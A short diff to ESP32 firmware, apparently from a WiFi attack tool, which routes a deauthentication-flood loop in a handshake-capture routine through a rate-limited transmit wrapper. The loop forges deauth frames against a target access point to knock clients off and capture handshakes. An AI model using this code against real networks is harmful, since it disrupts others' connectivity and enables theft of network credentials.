@@ -5,6 +5,7 @@
 #include <WiFi.h>
 #include <LittleFS.h>
 #include <esp_wifi.h>
+#include "radio_tx.h"  // phantom_safe_tx — enforced rate-limited TX
 #include "frames.h"
 #include "capture.h"
 #include "module.h"
@@ -47,7 +48,7 @@ static void hs_force_run(void *) {
   uint8_t f[64];
   for (int i = 0; i < 20 && hs_running; i++) {
     size_t n = f_deauth(f, BC, hs_bssid, 7);
-    esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+    phantom_safe_tx(WIFI_IF_AP, f, n, false);
     hs_deauths++;
     vTaskDelay(pdMS_TO_TICKS(200));
   }
